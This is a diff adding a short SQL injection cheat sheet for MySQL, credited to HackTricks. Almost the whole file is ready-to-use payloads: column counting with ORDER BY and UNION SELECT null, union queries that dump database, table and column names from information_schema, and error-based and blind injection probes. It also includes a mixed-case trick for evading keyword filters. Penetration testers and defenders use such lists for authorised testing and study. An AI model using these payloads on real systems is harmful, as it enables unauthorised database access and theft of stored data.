@@ -1,0 +1,29 @@
+# Union-based extraction (output visible). Source: HackTricks. MySQL examples.
+
+## 1) Column count — ORDER BY / GROUP BY until it breaks
+1' ORDER BY 1--+
+1' ORDER BY 2--+
+1' ORDER BY 3--+
+1' ORDER BY 4--+        # FALSE -> query uses 3 columns
+1' GROUP BY 4--+        # same idea
+# or add nulls until it works (null fits any column type):
+1' UNION SELECT null--
+1' UNION SELECT null,null--
+1' UNION SELECT null,null,null--     # worked -> 3 columns
+
+## 2) Extract db / table / column names (information_schema, MySQL; mixed-case dodges keyword filters)
+# Database names:
+-1' UniOn Select 1,2,gRoUp_cOncaT(0x7c,schema_name,0x7c) fRoM information_schema.schemata
+# Tables of a database:
+-1' UniOn Select 1,2,3,gRoUp_cOncaT(0x7c,table_name,0x7C) fRoM information_schema.tables wHeRe table_schema=[database]
+# Column names of a table:
+-1' UniOn Select 1,2,3,gRoUp_cOncaT(0x7c,column_name,0x7C) fRoM information_schema.columns wHeRe table_name=[table name]
+
+## Error-based (errors visible, output not) — leak via error message
+(select 1 and row(1,1)>(select count(*),concat(CONCAT(@@VERSION),0x3a,floor(rand()*2))x from (select 1 union select 2)a group by x limit 1))
+
+## Boolean blind (true/false content diff) — char by char
+?id=1 AND (SELECT SUBSTR(table_name,1,1) FROM information_schema.tables LIMIT 1)='A'
+
+## Error blind (force an error on a correct guess)
+AND (SELECT IF(1,(SELECT table_name FROM information_schema.tables),'a'))-- -
